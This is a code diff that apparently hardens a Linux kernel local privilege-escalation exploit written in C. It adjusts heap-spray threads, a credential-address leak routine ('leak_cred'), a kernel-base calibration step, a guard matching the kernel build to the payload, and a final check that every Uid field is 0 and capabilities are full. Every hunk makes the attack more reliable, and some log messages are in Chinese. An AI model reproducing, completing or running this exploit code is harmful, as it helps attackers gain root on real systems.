@@ -638,14 +638,17 @@ static int parse_events(const unsigned char *b, size_t n, struct ev *out,
 						if (!f->has_site && g_sniff_site >= 0 &&
 						    p + (size_t)g_sniff_site + 8 <= end)
 							lay_raw_capture(b, p, (size_t)(end - p));
-						if (g_lay_raw_n <= 3) {
+						if (g_lay_raw_n > 0 && g_lay_raw_n <= 3) {
 							logf("[raw] id=%u", type);
 							for (int w = 0; w < LAY_RAW_WORDS; w++)
 								logf(" %llx", (unsigned long long)
 								     g_lay_raw[g_lay_raw_n - 1][w]);
 							logf("\n");
 						}
-						e->site = u64(b, p + g_sniff_site);
+						/* only backfill sniffed site when format lacks it and sniff is valid; never use -1 or clobber f->site */
+						if (!f->has_site && g_sniff_site >= 0 &&
+						    p + (size_t)g_sniff_site + 8 <= end)
+							e->site = u64(b, p + g_sniff_site);
 						if (f->has_ptr &&
 						    p + (size_t)f->ptr + 8 <= end)
 							e->ptr = u64(b, p + f->ptr);
@@ -689,7 +692,7 @@ static int parse_events(const unsigned char *b, size_t n, struct ev *out,
 						e->pid = (int)u32(b, p + 4);
 						e->site = u64(b, p + g_sniff_site);
 						lay_raw_capture(b, p, (size_t)(end - p));
-						if (g_lay_raw_n <= 3) {
+						if (g_lay_raw_n > 0 && g_lay_raw_n <= 3) {
 							logf("[raw] id=%u", type);
 							for (int w = 0; w < LAY_RAW_WORDS; w++)
 								logf(" %llx", (unsigned long long)
@@ -997,7 +1000,7 @@ static uint64_t calibrate_base(struct ev *evs)
 	}
 	usleep(20000);
 	trace_stop();
-	cnt = harvest(evs, 600000);
+	cnt = harvest(evs, 400000);  /* capacity of g_evs */
 	{
 		int n1 = 0, nt = 0;
 
@@ -1283,8 +1286,12 @@ static int prepare_fragmented_range(void)
 	int fd = (int)syscall(SYS_memfd_create, "vma-page", 1);
 	void *base;
 
-	if (fd < 0 || ftruncate(fd, PAGE))
+	if (fd < 0)
 		return -1;
+	if (ftruncate(fd, PAGE)) {
+		close(fd);
+		return -1;
+	}
 	base = mmap(NULL, len, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
 	if (base == MAP_FAILED) {
 		close(fd);
@@ -1295,6 +1302,7 @@ static int prepare_fragmented_range(void)
 
 		if (mmap(want, PAGE, PROT_READ, MAP_SHARED | MAP_FIXED, fd, 0) !=
 		    want) {
+			munmap(base, len);
 			close(fd);
 			return -1;
 		}
@@ -1803,6 +1811,7 @@ static void *spray_thread(void *x)
 {
 	struct spray_arg *a = x;
 	int w = 0;
+	if (a->sock_count < 1) return NULL;
 
 	atomic_store(&a->tid, (int)syscall(SYS_gettid));
 	pin(a->cpu);
@@ -2393,6 +2402,11 @@ static uint64_t leak_cred(pid_t *out_pid, int *out_go, int *out_st,
 {
 	for (int attempt = 0; attempt < 4; attempt++) {
 		int go[2], st[2];
+		/* reset per-attempt candidates: stale addresses may point at freed/reused objects */
+		g_cred_loose = 0;
+		g_cred_exact = 0;
+		g_cred_loose_site = 0;
+		g_cred_exact_site = 0;
 		pid_t p;
 		long n;
 		int c, hello = 0;
@@ -2692,6 +2706,10 @@ int main(int argc, char **argv)
 				return 3;
 			}
 			logf("[guard] kernel build matches payload (%s)\n", kb);
+			} else {
+				logf("[guard] cannot read /proc/sys/kernel/osrelease — refusing to run（防止篡位）\n");
+				return 3;
+			}
 		}
 	}
 
@@ -2980,6 +2998,7 @@ int main(int argc, char **argv)
 		if (!uid4) {
 			logf("[!] cred verify: Uid 四段不全为 0（可能只改了 effective）\n");
 			logf("CHAIN_STOP:cred_verify\n");
+			park_forever("cred verify failed: uid four fields not all 0");
 		} else if (!caps) {
 			logf("[!] cred verify: uid 四段 0，但 CapEff 不是全量\n");
 		} else {
